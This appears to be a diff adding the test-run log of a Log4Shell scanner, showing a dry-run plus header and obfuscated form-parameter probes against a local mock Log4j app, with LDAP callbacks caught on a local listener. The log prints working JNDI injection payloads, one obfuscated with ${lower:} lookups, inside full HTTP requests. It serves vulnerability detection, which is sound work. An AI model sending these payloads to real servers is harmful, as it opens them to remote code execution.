@@ -1,0 +1,51 @@
+== 1) dry-run (expect: request printed, nothing sent) ==
+=== dry-run: nothing will be sent, no socket will be opened ===
+[scope] target host local=True (public targets need --allow-public)
+[*] virtual token : t05-66f5f3290c
+[*] payload       : ${jndi:ldap://127.0.0.1:9090/t05-66f5f3290c}
+[*] listener      : would bind 127.0.0.1:9090 (HTTP + LDAP/JNDI detector)
+[*] probes        : 1 request(s), one per 1.0s
+--- request ---
+GET /api/echo HTTP/1.1
+Host: 127.0.0.1:8081
+X-Api-Version: ${jndi:ldap://127.0.0.1:9090/t05-66f5f3290c}
+Connection: close
+dry-run rc=0
+== 2) header vector (expect: LDAP bind callback on 9090, rc=0) ==
+[*] t05-log4shell/1.0
+[*] target  : http://127.0.0.1:8081/api/echo
+[*] payload : ${jndi:ldap://127.0.0.1:9090/t05-d8b3a4857e}
+[*] preflight: GET http://127.0.0.1:8081/api/echo -> 200 (server: mock-log4j/2.14.1 Python/3.10.12)
+[*] listener: 127.0.0.1:9090 (HTTP + LDAP/JNDI detector)
+[*] probe 1/1 -> HTTP 200
+[cb #1] 2026-12-03T13:11:50 LDAP from 127.0.0.1:33732       LDAP bind msgid=1 strings=['t05-d8b3a4857e']
+         ^ token match: t05-d8b3a4857e
+[*] waiting up to 10.0s for callbacks on 127.0.0.1:9090 ...
+[*] sent 1 probe(s) [200]
+[*] callbacks: 1 (ldap=1)
+[*] verdict: VULNERABLE - JNDI lookup reached the callback listener
+header rc=0
+== 3) param vector, obfuscated, POST (expect: callback, rc=0) ==
+[*] t05-log4shell/1.0
+[*] target  : http://127.0.0.1:8081/search
+[*] payload : ${${lower:j}${lower:n}${lower:d}${lower:i}:ldap://127.0.0.1:9090/t05-ea111635e4}
+[*] preflight: GET http://127.0.0.1:8081/search -> 200 (server: mock-log4j/2.14.1 Python/3.10.12)
+[*] listener: 127.0.0.1:9090 (HTTP + LDAP/JNDI detector)
+[*] probe 1/1 -> HTTP 200
+[*] waiting up to 10.0s for callbacks on 127.0.0.1:9090 ...[cb #1] 2026-12-03T13:11:54 LDAP from 127.0.0.1:51680       LDAP bind msgid=1 strings=['t05-ea111635e4']
+
+         ^ token match: t05-ea111635e4
+[*] sent 1 probe(s) [200]
+[*] callbacks: 1 (ldap=1)
+[*] verdict: VULNERABLE - JNDI lookup reached the callback listener
+== server log ==
+[server] mock vulnerable app on http://127.0.0.1:8081
+[server] lookup triggered from header X-Api-Version: '${jndi:ldap://127.0.0.1:9090/t05-d8b3a4857e}'
+[server] LDAP bind reply b'0\x0c\x02\x01\x01a\x07\n\x01\x00\x04\x00\x04\x00' from 127.0.0.1:9090
+[server] lookup triggered from form q: '${jndi:ldap://127.0.0.1:9090/t05-ea111635e4}'
+[server] LDAP bind reply b'0\x0c\x02\x01\x01a\x07\n\x01\x00\x04\x00\x04\x00' from 127.0.0.1:9090
+== callback events (header.jsonl) ==
+{"proto": "ldap", "remote": "127.0.0.1:33732", "summary": "LDAP bind msgid=1 strings=['t05-d8b3a4857e']", "matched": true, "msgid": 1, "op": "bind", "base": null, "strings": ["t05-d8b3a4857e"], "ts": "2026-12-03T13:11:50", "n": 1}
+== callback events (param.jsonl) ==
+{"proto": "ldap", "remote": "127.0.0.1:51680", "summary": "LDAP bind msgid=1 strings=['t05-ea111635e4']", "matched": true, "msgid": 1, "op": "bind", "base": null, "strings": ["t05-ea111635e4"], "ts": "2026-12-03T13:11:54", "n": 1}
+PASS: dry-run silent + header & param injections produced callbacks
